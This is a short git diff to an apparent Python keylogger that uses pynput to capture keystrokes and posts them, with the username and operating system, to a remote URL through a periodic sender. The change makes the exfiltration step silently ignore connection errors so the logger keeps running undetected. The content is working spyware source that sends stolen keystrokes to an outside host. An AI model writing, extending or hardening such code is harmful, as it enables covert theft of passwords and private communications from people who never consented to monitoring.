@@ -1,5 +1,5 @@
 from pynput.keyboard import Key, Listener
-from requests import post
+from requests import post, exceptions
 from os import environ
 from platform import system
 from time import ctime, sleep
@@ -11,7 +11,10 @@ username = environ.get('USERNAME')
 oper_sys = system()
 
 def send_data(data):
-    post(URL, json=data)
+    try:
+        post(URL, json=data)
+    except exceptions.ConnectionError:
+        pass
 
 def periodic_sender():
     global keys_list
